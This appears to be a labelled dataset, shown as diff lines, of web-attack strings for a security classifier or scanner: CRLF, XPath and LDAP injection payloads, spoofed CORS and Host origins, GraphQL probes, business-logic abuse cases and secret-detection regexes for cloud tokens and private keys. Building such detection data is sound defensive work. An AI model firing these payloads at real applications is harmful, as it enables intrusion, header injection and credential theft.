+{"text": "access_level", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "user_type", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "staff", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "manager", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "permissions", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "*", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "all", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "Skip payment step → go directly to order confirmation", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "Change email without re-authentication", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "Reset password without security question", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "Access admin panel without admin role", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "Download paid content without purchase", "label": "business_logic", "malicious": 1, "severity": "high", "cwe_id": "CWE-840", "owasp_category": "A04:2021 - Insecure Design"}
+{"text": "%0d%0aSet-Cookie:crlftest=injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "%0d%0aX-CRLF-Test:injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "%0D%0ASet-Cookie:crlftest=injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "Set-Cookie:crlftest=injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "%23%0d%0aSet-Cookie:crlftest=injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "%E5%98%8A%E5%98%8DSet-Cookie:crlftest=injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "%0d%0aLocation:https://evil.com", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "%250d%250aSet-Cookie:crlftest=injected", "label": "crlf", "malicious": 1, "severity": "medium", "cwe_id": "CWE-93", "owasp_category": "A03:2021 - Injection"}
+{"text": "'", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "\"", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "' or '1'='1", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "' or ''='", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "'] | //* | //*['", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "' and count(/*)=1 and '1'='1", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "x' or name()='username' or 'x'='y", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "') or ('1'='1", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "*", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "count(//*)", "label": "xpath", "malicious": 1, "severity": "high", "cwe_id": "CWE-643", "owasp_category": "A03:2021 - Injection"}
+{"text": "*", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "*)(uid=*))(|(uid=*", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "*)(|(objectclass=*))", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "*))%00", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": ")(cn=*", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin*)((|userPassword=*)", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "*)(mail=*)", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "*()|%26'", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "*)(|(password=*))", "label": "ldap", "malicious": 1, "severity": "high", "cwe_id": "CWE-90", "owasp_category": "A03:2021 - Injection"}
+{"text": "https://evil-cybrient-test.com", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "arbitrary external origin reflection", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "null", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "null origin trust", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "https://evil-cybrient-test.com.target", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "suffix-match bypass", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "http://localhost.evil-cybrient-test.com", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "prefix/substring trust", "label": "cors", "malicious": 1, "severity": "medium", "cwe_id": "CWE-942", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "evil-cybrient-test.com", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "Host", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "X-Forwarded-Host", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "X-Host", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "X-Forwarded-Server", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "Forwarded", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "host=evil-cybrient-test.com", "label": "host_header", "malicious": 1, "severity": "medium", "cwe_id": "CWE-644", "owasp_category": "A03:2021 - Injection"}
+{"text": "/graphql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/graphiql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/api/graphql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/v1/graphql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/v2/graphql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/query", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/api/graphiql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/console", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/graphql/console", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "/gql", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "{__schema{queryType{name} types{name kind}}}", "label": "graphql", "malicious": 1, "severity": "medium", "cwe_id": "CWE-200", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "frame-ancestors", "label": "clickjacking", "malicious": 1, "severity": "medium", "cwe_id": "CWE-1021", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "x-frame-options", "label": "clickjacking", "malicious": 1, "severity": "medium", "cwe_id": "CWE-1021", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "content-security-policy", "label": "clickjacking", "malicious": 1, "severity": "medium", "cwe_id": "CWE-1021", "owasp_category": "A05:2021 - Security Misconfiguration"}
+{"text": "aws_access_key_id", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "AKIA[0-9A-Z]{16}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "aws_secret_access_key", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "(?i)aws(.{0,20})?(secret|private).{0,20}[=:][^\\s\\\"']{30,45}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "google_api_key", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "AIza[0-9A-Za-z\\-_]{35}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "google_oauth", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "ya29\\.[0-9A-Za-z\\-_]+", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "slack_token", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "xox[baprs]-[0-9A-Za-z-]{10,48}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "slack_webhook", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "https://hooks\\.slack\\.com/services/T[0-9A-Za-z_]+/B[0-9A-Za-z_]+/[0-9A-Za-z_]+", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "github_token", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "gh[pousr]_[0-9A-Za-z]{36}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "stripe_live_secret", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "sk_live_[0-9A-Za-z]{24,}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "stripe_pub", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "pk_live_[0-9A-Za-z]{24,}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "rsa_private_key", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "-----BEGIN (?:RSA |EC |OPENSSH |DSA )?PRIVATE KEY-----", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "jwt", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "eyJ[A-Za-z0-9_-]{10,}\\.eyJ[A-Za-z0-9_-]{10,}\\.[A-Za-z0-9_-]{10,}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "generic_api_key", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "(?i)(api[_-]?key|apikey|secret|token)[\\\"']?\\s*[:=]\\s*[\\\"'][0-9a-zA-Z\\-_]{20,}[\\\"']", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "twilio_sid", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "AC[0-9a-fA-F]{32}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "mailgun_key", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "key-[0-9a-zA-Z]{32}", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "firebase_url", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
+{"text": "https://[a-z0-9\\-]+\\.firebaseio\\.com", "label": "secrets", "malicious": 1, "severity": "high", "cwe_id": "CWE-312", "owasp_category": "A02:2021 - Cryptographic Failures"}
